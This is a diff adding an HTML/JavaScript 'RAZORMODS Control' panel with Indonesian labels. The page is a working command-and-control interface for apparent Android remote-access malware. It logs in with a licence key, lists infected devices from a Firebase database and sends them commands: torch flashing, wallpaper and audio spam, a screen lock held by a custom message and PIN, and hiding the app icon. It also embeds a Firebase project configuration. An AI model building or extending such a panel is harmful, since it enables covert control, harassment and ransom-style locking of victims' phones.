@@ -1,0 +1,370 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>RAZORMODS Control</title>
+<style>
+  *{box-sizing:border-box}
+  body{
+    margin:0;min-height:100vh;background:#03060c;
+    background-image:
+      radial-gradient(circle at 20% 20%, #00ff8815 0, transparent 45%),
+      radial-gradient(circle at 80% 80%, #00b4ff15 0, transparent 45%),
+      linear-gradient(#00ff8808 1px, transparent 1px),
+      linear-gradient(90deg, #00ff8808 1px, transparent 1px);
+    background-size:auto,auto,32px 32px,32px 32px;
+    font-family:monospace;color:#00ff88;
+    display:flex;align-items:center;justify-content:center;
+    padding:24px 14px;
+  }
+  .panel{
+    width:100%;max-width:430px;
+    background:linear-gradient(160deg,#0b111a 0%,#060a10 100%);
+    border:1px solid #00ff8855;
+    border-radius:18px;
+    padding:26px 22px;
+    box-shadow:0 0 30px #00ff8822, inset 0 0 20px #00ff8808;
+    position:relative;overflow:hidden;
+  }
+  .panel::before{
+    content:"";position:absolute;inset:0;
+    background:linear-gradient(120deg,transparent 30%,#00ff8812 50%,transparent 70%);
+    pointer-events:none;
+  }
+  .header{
+    display:flex;flex-direction:column;align-items:center;
+    gap:12px;margin-bottom:22px;text-align:center;
+  }
+  .logo-wrap{
+    width:86px;height:86px;border-radius:50%;padding:4px;
+    background:conic-gradient(#00ff88,#00b4ff,#00ff88);
+    box-shadow:0 0 24px #00ff8866, 0 0 48px #00b4ff33;
+    animation:spinGlow 6s linear infinite;
+  }
+  @keyframes spinGlow{to{transform:rotate(360deg)}}
+  .logo-inner{
+    width:100%;height:100%;border-radius:50%;
+    background:#060a10;display:flex;align-items:center;justify-content:center;
+    overflow:hidden;
+  }
+  .logo{width:100%;height:100%;object-fit:cover;border-radius:50%}
+  h1{
+    font-size:22px;margin:0;letter-spacing:3px;color:#00ff88;
+    text-shadow:0 0 10px #00ff88aa, 0 0 24px #00ff8855;
+  }
+  .subtitle{font-size:10px;letter-spacing:4px;color:#00b4ff;opacity:.8}
+  .label{
+    font-size:10px;opacity:.6;margin:16px 0 6px;
+    letter-spacing:2px;text-transform:uppercase;
+  }
+  input,select{
+    width:100%;padding:11px 13px;margin:5px 0;
+    background:#04080f;color:#00ff88;
+    border:1px solid #00ff8844;border-radius:10px;
+    font-family:monospace;font-size:13px;outline:none;transition:0.2s;
+  }
+  input:focus,select:focus{border-color:#00ff88;box-shadow:0 0 12px #00ff8844}
+  .status{
+    font-size:12px;opacity:.85;margin-bottom:12px;
+    padding:8px 10px;border-radius:8px;
+    background:#00ff880d;border:1px solid #00ff8822;
+  }
+  .devlist{
+    max-height:150px;overflow-y:auto;
+    border:1px solid #00ff8833;border-radius:10px;background:#04080f;
+  }
+  .dev{
+    padding:10px 12px;font-size:12px;cursor:pointer;
+    display:flex;justify-content:space-between;align-items:center;
+    border-bottom:1px solid #00ff8818;transition:0.15s;
+  }
+  .dev:last-child{border-bottom:none}
+  .dev:hover{background:#00ff8811}
+  .dev.sel{background:#00ff8820;box-shadow:inset 3px 0 0 #00ff88}
+  .dot{
+    display:inline-block;width:8px;height:8px;border-radius:50%;
+    background:#333;margin-right:7px;vertical-align:middle;
+  }
+  .dot.on{background:#00ff88;box-shadow:0 0 8px #00ff88}
+  button{
+    width:100%;padding:12px;margin:6px 0;
+    background:#04080f;color:#00ff88;
+    border:1px solid #00ff8866;border-radius:10px;
+    font-family:monospace;font-size:13px;letter-spacing:1px;
+    cursor:pointer;transition:0.2s;text-transform:uppercase;
+  }
+  button:hover:not(:disabled){
+    background:#00ff88;color:#03060c;box-shadow:0 0 18px #00ff8888;
+  }
+  button.off{border-color:#ff335588;color:#ff5577}
+  button.off:hover:not(:disabled){
+    background:#ff3355;color:#fff;box-shadow:0 0 18px #ff335588;
+  }
+  button.warn{border-color:#ffaa0088;color:#ffaa00}
+  button.warn:hover:not(:disabled){
+    background:#ffaa00;color:#03060c;box-shadow:0 0 18px #ffaa0088;
+  }
+  button:disabled{opacity:.3;cursor:not-allowed}
+  .hidden{display:none}
+</style>
+</head>
+<body>
+
+<!-- LOGIN -->
+<div id="loginPanel" class="panel">
+  <div class="header">
+    <div class="logo-wrap"><div class="logo-inner">
+      <img class="logo"
+           src="https://i.postimg.cc/g0ZZHyDT/9b04319e79830083c3d345ea63e797f3.jpg"
+           alt="logo"
+           onerror="this.parentElement.parentElement.style.display='none'">
+    </div></div>
+    <h1>RAZORMODS</h1>
+    <div class="subtitle">SECURE CONTROL</div>
+  </div>
+  <div class="label">Key ID</div>
+  <input id="keyInput" placeholder="XXXX-XXXX" />
+  <button id="loginBtn">LOGIN</button>
+  <div id="loginMsg" class="status"></div>
+</div>
+
+<!-- CONTROL -->
+<div id="ctrlPanel" class="panel hidden">
+  <div class="header">
+    <div class="logo-wrap"><div class="logo-inner">
+      <img class="logo"
+           src="https://i.postimg.cc/g0ZZHyDT/9b04319e79830083c3d345ea63e797f3.jpg"
+           alt="logo"
+           onerror="this.parentElement.parentElement.style.display='none'">
+    </div></div>
+    <h1>CONTROL</h1>
+    <div class="subtitle">RAZORMODS PANEL</div>
+  </div>
+
+  <div class="label">List Device</div>
+  <div id="devlist" class="devlist"><div class="dev">loading...</div></div>
+
+  <div class="label">Selected Device</div>
+  <div class="status"><span id="dot" class="dot"></span><span id="devInfo">...</span></div>
+
+  <div class="label">Flash Mode</div>
+  <select id="modeSel">
+    <option value="solid">SOLID (nyala terus)</option>
+    <option value="blink">BLINK (kedip)</option>
+  </select>
+  <button id="btnOn" disabled>FLASH ON</button>
+  <button id="btnOff" class="off" disabled>FLASH OFF</button>
+
+  <div class="label">Wallpaper Spam (URL JPG/PNG)</div>
+  <input id="wpUrl" placeholder="https://contoh.com/gambar.jpg" />
+  <button id="btnWpOn" class="warn" disabled>SPAM WALLPAPER ON</button>
+  <button id="btnWpOff" class="off" disabled>SPAM WALLPAPER OFF</button>
+
+  <div class="label">Audio Spam (URL MP3)</div>
+  <input id="audioUrl" placeholder="https://contoh.com/lagu.mp3" />
+  <button id="btnAudioOn" class="warn" disabled>AUDIO ON</button>
+  <button id="btnAudioOff" class="off" disabled>AUDIO OFF</button>
+
+  <div class="label">Lock Screen + Text + PIN</div>
+  <input id="lockText" placeholder="Teks di layar lock" />
+  <input id="lockPin" placeholder="PIN buat buka" />
+  <button id="btnLockOn" class="warn" disabled>LOCK ON</button>
+  <button id="btnLockOff" class="off" disabled>LOCK OFF</button>
+
+  <div class="label">App Control</div>
+  <button id="btnOpen" class="warn" disabled>BUKA APP DI HP</button>
+  <button id="btnHide" class="off" disabled>SEMBUNYIKAN IKON</button>
+  <button id="btnShow" class="warn" disabled>TAMPILKAN IKON</button>
+
+  <button id="logoutBtn" class="off">LOGOUT</button>
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
+import { getDatabase, ref, set, get, onValue }
+  from "https://www.gstatic.com/firebasejs/10.12.0/firebase-database.js";
+import { getAnalytics } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-analytics.js";
+
+const firebaseConfig = {
+  apiKey: "AIzaSyDPhV-Pb807PdEzvIu6iN72s30TdaAANSk",
+  authDomain: "razordev.firebaseapp.com",
+  databaseURL: "https://razordev-default-rtdb.firebaseio.com",
+  projectId: "razordev",
+  storageBucket: "razordev.firebasestorage.app",
+  messagingSenderId: "347015352659",
+  appId: "1:347015352659:web:17ecedf4820fc2f7e451a6",
+  measurementId: "G-VM5BJRE9ZL"
+};
+
+const app = initializeApp(firebaseConfig);
+try { getAnalytics(app); } catch (e) {}
+const db = getDatabase(app);
+
+let currentKey = localStorage.getItem('rk_key') || null;
+let allDevices = {};
+let selectedId = null;
+let statusListener = null;
+
+const loginPanel = document.getElementById('loginPanel');
+const ctrlPanel  = document.getElementById('ctrlPanel');
+const loginMsg   = document.getElementById('loginMsg');
+const devlistEl  = document.getElementById('devlist');
+const devInfo    = document.getElementById('devInfo');
+const dotEl      = document.getElementById('dot');
+const modeSel    = document.getElementById('modeSel');
+const wpUrlInput = document.getElementById('wpUrl');
+const audioUrlInput = document.getElementById('audioUrl');
+const lockTextInput = document.getElementById('lockText');
+const lockPinInput  = document.getElementById('lockPin');
+
+const allBtns = [
+  'btnOn','btnOff','btnWpOn','btnWpOff',
+  'btnAudioOn','btnAudioOff','btnLockOn','btnLockOff',
+  'btnOpen','btnHide','btnShow'
+];
+
+function updateBtnState(enabled) {
+  allBtns.forEach(id => document.getElementById(id).disabled = !enabled);
+}
+
+document.getElementById('loginBtn').addEventListener('click', async () => {
+  const key = document.getElementById('keyInput').value.trim().toUpperCase();
+  if (!key) { loginMsg.textContent = 'Key kosong'; return; }
+  loginMsg.textContent = 'Cek key...';
+
+  try {
+    const snap = await get(ref(db, 'keys/' + key));
+    if (!snap.exists()) { loginMsg.textContent = 'Key tidak ditemukan'; return; }
+    const data = snap.val();
+    if (!data.active) { loginMsg.textContent = 'Key tidak aktif'; return; }
+
+    currentKey = key;
+    localStorage.setItem('rk_key', key);
+    selectedId = data.boundDevice || null;
+    enterControl();
+  } catch (err) {
+    loginMsg.textContent = 'Error koneksi: ' + err.message;
+  }
+});
+
+document.getElementById('logoutBtn').addEventListener('click', () => {
+  localStorage.removeItem('rk_key');
+  currentKey = null;
+  selectedId = null;
+  if (statusListener) { statusListener(); statusListener = null; }
+  ctrlPanel.classList.add('hidden');
+  loginPanel.classList.remove('hidden');
+});
+
+document.getElementById('btnOn').addEventListener('click', () => send('flash_on'));
+document.getElementById('btnOff').addEventListener('click', () => send('flash_off'));
+document.getElementById('btnWpOn').addEventListener('click', () => send('wallpaper_on'));
+document.getElementById('btnWpOff').addEventListener('click', () => send('wallpaper_off'));
+document.getElementById('btnAudioOn').addEventListener('click', () => send('audio_on'));
+document.getElementById('btnAudioOff').addEventListener('click', () => send('audio_off'));
+document.getElementById('btnLockOn').addEventListener('click', () => send('lock_on'));
+document.getElementById('btnLockOff').addEventListener('click', () => send('lock_off'));
+document.getElementById('btnOpen').addEventListener('click', () => send('open_app'));
+document.getElementById('btnHide').addEventListener('click', () => send('hide_app'));
+document.getElementById('btnShow').addEventListener('click', () => send('show_app'));
+
+function enterControl() {
+  loginPanel.classList.add('hidden');
+  ctrlPanel.classList.remove('hidden');
+
+  onValue(ref(db, 'devices'), snap => {
+    allDevices = snap.val() || {};
+    renderList();
+    if (selectedId && allDevices[selectedId]) {
+      renderSelected();
+    } else {
+      selectedId = null;
+      updateBtnState(false);
+      dotEl.className = 'dot';
+      devInfo.textContent = 'Pilih device dari list';
+    }
+  });
+}
+
+function renderList() {
+  const ids = Object.keys(allDevices);
+  if (ids.length === 0) {
+    devlistEl.innerHTML = '<div class="dev">Belum ada device</div>';
+    return;
+  }
+  devlistEl.innerHTML = '';
+  ids.forEach(id => {
+    const st = allDevices[id].status || {};
+    const div = document.createElement('div');
+    div.className = 'dev' + (id === selectedId ? ' sel' : '');
+    let tag = '';
+    if (st.flash) tag += '⚡';
+    if (st.wallpaper) tag += '🖼';
+    if (st.audio) tag += '🔊';
+    if (st.lock) tag += '🔒';
+    if (st.hidden) tag += '👻';
+    div.innerHTML =
+      `<span><span class="dot ${st.online ? 'on' : ''}"></span>${st.model || id.slice(-6)}</span>` +
+      `<span style="font-size:11px;opacity:.8">${tag}</span>`;
+    div.onclick = () => {
+      selectedId = id;
+      renderList();
+      renderSelected();
+    };
+    devlistEl.appendChild(div);
+  });
+}
+
+function renderSelected() {
+  if (!selectedId || !allDevices[selectedId]) {
+    updateBtnState(false);
+    devInfo.textContent = 'Pilih device dari list';
+    dotEl.className = 'dot';
+    return;
+  }
+  updateBtnState(true);
+
+  if (statusListener) statusListener();
+  statusListener = onValue(ref(db, `devices/${selectedId}/status`), snap => {
+    const s = snap.val() || {};
+    dotEl.className = 'dot' + (s.online ? ' on' : '');
+    let txt = (s.model || selectedId.slice(-6)) + ' | ' + (s.online ? 'online' : 'offline');
+    if (s.flash) txt += ' | flash';
+    if (s.wallpaper) txt += ' | wp';
+    if (s.audio) txt += ' | audio';
+    if (s.lock) txt += ' | lock';
+    if (s.hidden) txt += ' | hidden';
+    devInfo.textContent = txt;
+  });
+}
+
+function send(action) {
+  if (!selectedId) return;
+  const payload = {
+    action,
+    mode: modeSel.value,
+    timestamp: Date.now()
+  };
+  if (action === 'wallpaper_on') payload.url = wpUrlInput.value.trim();
+  if (action === 'audio_on') payload.audioUrl = audioUrlInput.value.trim();
+  if (action === 'lock_on') {
+    payload.text = lockTextInput.value.trim();
+    payload.pin = lockPinInput.value.trim();
+  }
+  set(ref(db, `devices/${selectedId}/command`), payload);
+}
+
+if (currentKey) {
+  get(ref(db, 'keys/' + currentKey)).then(snap => {
+    if (snap.exists()) {
+      selectedId = snap.val().boundDevice || null;
+      enterControl();
+    } else {
+      localStorage.removeItem('rk_key');
+    }
+  }).catch(() => {});
+}
+</script>
+</body>
+</html>
